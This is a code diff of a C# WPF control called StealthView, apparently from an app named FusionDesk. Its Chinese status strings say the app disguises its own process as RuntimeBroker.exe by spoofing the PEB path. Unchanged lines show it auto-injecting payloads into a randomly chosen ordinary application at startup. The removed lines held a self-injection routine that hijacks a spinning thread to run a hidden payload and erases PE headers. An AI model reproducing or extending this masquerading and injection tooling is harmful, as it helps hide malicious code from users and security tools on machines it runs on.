@@ -3,7 +3,6 @@ using System.Collections.Generic;
 using System.Collections.ObjectModel;
 using System.Diagnostics;
 using System.Linq;
-using System.Threading;
 using System.Threading.Tasks;
 using System.Windows;
 using System.Windows.Controls;
@@ -98,10 +97,9 @@ public partial class StealthView : UserControl, IDisposable
 
     private void UpdateSelfState()
     {
-        bool injectedSelf = injected.ContainsKey(Environment.ProcessId);
         SelfState.Text = SelfDisguise.IsDisguised
-            ? "当前进程已隐藏：RuntimeBroker.exe（PEB 路径 C:\\Windows\\System32\\RuntimeBroker.exe）" + (injectedSelf ? "，已注入自身载荷" : "")
-            : "当前进程未隐藏：FusionDesk.exe" + (injectedSelf ? "，已注入自身载荷" : "");
+            ? "当前进程已隐藏：RuntimeBroker.exe（PEB 路径 C:\\Windows\\System32\\RuntimeBroker.exe）"
+            : "当前进程未隐藏：FusionDesk.exe";
     }
 
     internal void RefreshList()
@@ -184,40 +182,6 @@ public partial class StealthView : UserControl, IDisposable
         if (targets.Count == 0) { Message?.Invoke("启动自动注入：没有可注入的普通应用。"); return; }
         ProcessEntry entry = targets[Random.Shared.Next(targets.Count)];
         _ = InjectManyAsync(new List<ProcessEntry> { entry }, Options, $"启动自动注入（{entry.Name}）");
-    }
-
-    // 主进程自身也注入隐藏载荷：不拉工作子进程，只让载荷进入内存并擦除其 PE 头。
-    internal void SelfInject()
-    {
-        if (disposed) return;
-        int pid = Environment.ProcessId;
-        if (injected.ContainsKey(pid) && IsAlive(pid)) return;
-        _ = InjectSelfAsync(pid, Options with { HideChild = false, EraseHeaders = true });
-    }
-
-    private async Task InjectSelfAsync(int pid, StealthOptions options)
-    {
-        // 起一个短暂的自旋线程，让注入器优先劫持它执行载荷后恢复，避免退回新建隐藏线程。
-        int stop = 0, ready = 0;
-        var spinner = new Thread(() =>
-        {
-            Volatile.Write(ref ready, 1);
-            int spin = 0;
-            while (Volatile.Read(ref stop) == 0) { spin = unchecked(spin + 1); Thread.SpinWait(10); }
-        }) { IsBackground = true };
-        spinner.Start();
-        while (Volatile.Read(ref ready) == 0) Thread.Sleep(1);
-        Thread.Sleep(20);
-        InjectionResult result;
-        try { result = await Task.Run(() => StealthInjector.Inject(pid, options)); }
-        catch (Exception ex) { result = new InjectionResult(false, pid, "主进程", ex.Message); }
-        finally { Volatile.Write(ref stop, 1); spinner.Join(500); }
-        if (disposed) return;
-        Record(new StealthRecordRow(result));
-        if (result.Ok) injected[pid] = result;
-        UpdateSelfState();
-        RefreshRows();
-        Message?.Invoke(result.Ok ? $"主进程：{result.Message}" : $"主进程注入失败：{result.Message}");
     }
 
     private async Task InjectManyAsync(List<ProcessEntry> targets, StealthOptions options, string label)
